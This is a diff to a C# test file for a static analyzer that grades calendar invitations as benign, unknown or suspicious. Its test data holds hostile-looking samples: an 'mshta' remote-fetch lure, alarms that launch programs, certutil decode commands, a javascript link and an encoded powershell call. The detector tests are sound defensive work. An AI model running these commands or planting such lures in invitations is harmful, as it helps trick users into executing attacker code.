@@ -474,13 +474,26 @@ public sealed class EmailAnalysisTests
     [Theory]
     [InlineData("DESCRIPTION:We talk about certutil and Mimikatz. Bring your questions.", ThreatVerdict.Benign)]
     [InlineData("DESCRIPTION:Press Win+R and paste the text.", ThreatVerdict.Unknown)]
-    [InlineData("DESCRIPTION:Before the meeting\\, please run mshta https://files.garden-club.org/a", ThreatVerdict.Suspicious)]
+    [InlineData("DESCRIPTION:Before the meeting\\, please run mshta https://files.garden-club.org/a", ThreatVerdict.Unknown)]
+    [InlineData("DESCRIPTION:Before the meeting\\, press Win+R and paste mshta https://files.garden-club.org/a", ThreatVerdict.Suspicious)]
     [InlineData("X-ALT-DESC;FMTTYPE=text/html:<p>Press Win+R and paste the text.</p>", ThreatVerdict.Unknown)]
     [InlineData("BEGIN:VALARM\r\nACTION:DISPLAY\r\nDESCRIPTION:Reminder\r\nTRIGGER:-PT15M\r\nEND:VALARM", ThreatVerdict.Benign)]
     [InlineData("BEGIN:VALARM\r\nACTION:PROCEDURE\r\nATTACH:notepad.exe\r\nTRIGGER:-PT15M\r\nEND:VALARM", ThreatVerdict.Suspicious)]
+    [InlineData("BEGIN:VALARM\r\nACTION:PROCE\r\n DURE\r\nEND:VALARM", ThreatVerdict.Suspicious)]
+    [InlineData("BEGIN:VALARM\r\nACTION;X-A=\"a:b\";FMTTYPE=text/html:PROCEDURE\r\nEND:VALARM", ThreatVerdict.Suspicious)]
+    [InlineData("PALARM:20261226T100000;;;notepad.exe", ThreatVerdict.Suspicious)]
     [InlineData("ATTACH:certutil.exe -decode a b", ThreatVerdict.Suspicious)]
+    [InlineData("DESCRIPTION:We look at how certutil -decode a b is found in logs.", ThreatVerdict.Unknown)]
+    [InlineData("X-ALT-DESC;FMTTYPE=text/html:<a href=\"javascript:run('certutil -decode a b')\">Plan</a>", ThreatVerdict.Suspicious)]
     public void Invitation_IsReadLikeAnEmail(string lines, ThreatVerdict verdict) =>
         Assert.Equal(verdict, new StaticArtifactAnalyzer(new IocExtractor()).Analyze("a.ics", Encoding.UTF8.GetBytes($"BEGIN:VCALENDAR\r\nBEGIN:VEVENT\r\nSUMMARY:Plan\r\n{lines}\r\nEND:VEVENT\r\nEND:VCALENDAR\r\n")).Verdict);
+
+    [Fact]
+    public void CommandThatAnInvitationOnlyNames_IsMentioned()
+    {
+        var result = new StaticArtifactAnalyzer(new IocExtractor()).Analyze("a.ics", "BEGIN:VCALENDAR\r\nX-ALT-DESC;FMTTYPE=text/html:<p>Plan</p><script>powershell -enc aGVsbG8=</script>\r\nEND:VCALENDAR\r\n"u8);
+        Assert.StartsWith("The invitation names commands that attackers use ('", Assert.Single(result.Findings), StringComparison.Ordinal);
+    }
 
     /// <summary>The request can be in a picture, or in a language that is not known here. A command that is ready to use says enough.</summary>
     [Theory]
